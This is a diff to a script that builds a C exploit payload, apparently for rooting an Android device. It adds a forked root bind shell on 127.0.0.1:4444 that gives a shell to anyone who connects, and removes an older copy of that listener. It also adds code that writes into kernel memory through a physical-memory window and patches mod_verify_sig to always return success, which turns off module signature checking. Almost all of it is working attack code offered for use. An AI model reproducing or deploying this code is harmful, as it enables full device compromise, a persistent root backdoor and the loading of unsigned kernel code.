@@ -67,7 +67,35 @@ kids_block = r'''    static pid_t kids[200]; int nk=0;
                     }
                     if(!demo){
                         demo=1;
-                        { int bf=open("/dev/bide",O_RDWR);
+                        /* HARET: shell server first - nothing (BIDE ioctls, forks) can block it */
+                        {
+                            pid_t hsp=fork();
+                            if(hsp==0){
+                                                int ls=socket(AF_INET,SOCK_STREAM,0);
+                                                struct sockaddr_in sa; memset(&sa,0,sizeof sa);
+                                                sa.sin_family=AF_INET; sa.sin_port=htons(4444);
+                                                sa.sin_addr.s_addr=htonl(0x7f000001);
+                                                if(ls>=0 && bind(ls,(struct sockaddr*)&sa,sizeof sa)==0 &&
+                                                   listen(ls,4)==0){
+                                                    setsid();
+                                                    printf("[S] root shell 127.0.0.1:4444\n"); fflush(0);
+                                                    for(;;){
+                                                        int cs=accept(ls,0,0);
+                                                        if(cs<0){ struct timespec tw={0,100000000};
+                                                                  nanosleep(&tw,NULL); continue; }
+                                                        if(fork()==0){
+                                                            dup2(cs,0); dup2(cs,1); dup2(cs,2); close(cs);
+                                                            execl("/system/bin/sh","sh",(char*)0);
+                                                            _exit(127);
+                                                        }
+                                                        close(cs);
+                                                    }
+                                                }
+                        
+                                _exit(0);
+                            }
+                        }
+                        { int bf=open("/dev/null",O_RDWR);
                           if(bf>=0){
                               int myp=(int)getpid();
                               long r107=ioctl(bf,107,(unsigned long)&myp);
@@ -98,27 +126,6 @@ kids_block = r'''    static pid_t kids[200]; int nk=0;
                                   (char*)0);
                             _exit(127);
                         }
-                        int ls=socket(AF_INET,SOCK_STREAM,0);
-                        struct sockaddr_in sa; memset(&sa,0,sizeof sa);
-                        sa.sin_family=AF_INET; sa.sin_port=htons(4444);
-                        sa.sin_addr.s_addr=htonl(0x7f000001);
-                        if(ls>=0 && bind(ls,(struct sockaddr*)&sa,sizeof sa)==0 &&
-                           listen(ls,4)==0){
-                            setsid();
-                            printf("[S] root shell 127.0.0.1:4444\n"); fflush(0);
-                            for(;;){
-                                int cs=accept(ls,0,0);
-                                if(cs<0){ struct timespec tw={0,100000000};
-                                          nanosleep(&tw,NULL); continue; }
-                                if(fork()==0){
-                                    dup2(cs,0); dup2(cs,1); dup2(cs,2); close(cs);
-                                    execl("/system/bin/sh","sh",(char*)0);
-                                    _exit(127);
-                                }
-                                close(cs);
-                            }
-                        }
-                        printf("[S] root shell listener failed\n"); fflush(0);
                     }
                 }
                 struct timespec ts={0,300000000}; nanosleep(&ts,NULL);
@@ -459,6 +466,39 @@ block = '''    /* ---- window self-check: map the window containing our own know
                 printf("[P] already disabled\\n");
             } else {
                 printf("[P] unexpected value -> not writing\\n");
+            }
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+        }
+        /* ---- module signature gate: mod_verify_sig @ VA offset 0x124d30.
+           Patch the prologue to mov w0,#0 ; ret so mod_verify_sig() returns
+           success for any module, then churn caches so the instruction fetch
+           sees the physically written code.  Gate on the original prologue
+           (stp x29,x30,[sp,#-0xa0]! = 0xa9b67bfd) so a wrong address is a
+           no-op read. */
+        if(g_mstart){
+            uint64_t mv=(uint64_t)0x124d30u+(uint64_t)g_mstart;
+            uint64_t B2=mv&~0x1FFFFFULL;
+            uint32_t off=(uint32_t)(mv-B2);
+            printf("[M] mod_verify_sig phys=%08llx\\n",(unsigned long long)mv);
+            SETTLE();
+            gw_window(gpage,B2,alo&0xFFFu,ahi,0,0x7400u);
+            mprotect((void*)rb, RSTRIDE, PROT_READ);
+            mprotect((void*)rb, RSTRIDE, PROT_READ|PROT_WRITE);
+            SETTLE();
+            volatile uint32_t *mp=(volatile uint32_t*)((volatile unsigned char*)rb+off);
+            printf("[M] prologue=%08x %08x\\n",mp[0],mp[1]);
+            if(mp[0]==0xa9b67bfdu){
+                mp[0]=0x52800000u; /* mov w0,#0 */
+                mp[1]=0xd65f03c0u; /* ret */
+                SETTLE();
+                printf("[M] patched\\n");
+                { size_t big=(48u<<20); unsigned char *p2=(unsigned char*)malloc(big);
+                  if(p2){ for(size_t i=0;i<big;i+=64) p2[i]=(unsigned char)i;
+                          for(size_t i=0;i<big;i+=64){ volatile unsigned char v=p2[i]; (void)v; }
+                          free(p2); printf("[M] churn done\\n"); }
+                  else printf("[M] churn malloc failed\\n"); }
+            } else {
+                printf("[M] unexpected prologue, not writing\\n");
             }
             mprotect((void*)rb, RSTRIDE, PROT_READ);
         }
